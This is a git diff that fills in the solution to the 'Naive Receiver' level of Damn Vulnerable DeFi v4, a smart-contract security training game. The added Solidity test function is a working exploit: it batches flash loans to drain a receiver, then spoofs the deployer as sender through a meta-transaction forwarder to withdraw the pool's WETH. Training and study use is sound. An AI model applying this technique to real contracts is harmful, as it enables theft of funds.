@@ -1,6 +1,6 @@
 // SPDX-License-Identifier: MIT
 // Damn Vulnerable DeFi v4 (https://damnvulnerabledefi.xyz)
-pragma solidity =0.8.25;
+pragma solidity ^0.8.0;
 
 import {Test, console} from "forge-std/Test.sol";
 import {NaiveReceiverPool, Multicall, WETH} from "../../src/naive-receiver/NaiveReceiverPool.sol";
@@ -76,10 +76,48 @@ contract NaiveReceiverChallenge is Test {
     /**
      * CODE YOUR SOLUTION HERE
      */
-    function test_naiveReceiver() public checkSolvedByPlayer {
-        
+function test_naiveReceiver() public checkSolvedByPlayer {
+    bytes[] memory calls = new bytes[](11);
+
+    // 10 flash loans para drenar los 10 ETH del receiver al pool
+    for (uint256 i = 0; i < 10; i++) {
+        calls[i] = abi.encodeCall(
+            NaiveReceiverPool.flashLoan,
+            (receiver, address(weth), 1, "")
+        );
     }
 
+    // 11va llamada: withdraw a recovery con 20 bytes de deployer al final
+    bytes memory withdrawData = abi.encodeCall(
+        NaiveReceiverPool.withdraw,
+        (WETH_IN_POOL + WETH_IN_RECEIVER, payable(recovery))
+    );
+    calls[10] = abi.encodePacked(withdrawData, deployer);
+
+    bytes memory multicallData = abi.encodeCall(Multicall.multicall, (calls));
+
+    BasicForwarder.Request memory request = BasicForwarder.Request({
+        from: player,
+        target: address(pool),
+        value: 0,
+        gas: 5_000_000,
+        nonce: forwarder.nonces(player),
+        data: multicallData,
+        deadline: block.timestamp + 1 hours
+    });
+
+    bytes32 digest = keccak256(
+        abi.encodePacked(
+            "\x19\x01",
+            forwarder.domainSeparator(),
+            forwarder.getDataHash(request)
+        )
+    );
+    (uint8 v, bytes32 r, bytes32 s) = vm.sign(playerPk, digest);
+    bytes memory signature = abi.encodePacked(r, s, v);
+
+    forwarder.execute(request, signature);
+}
     /**
      * CHECKS SUCCESS CONDITIONS - DO NOT TOUCH
      */
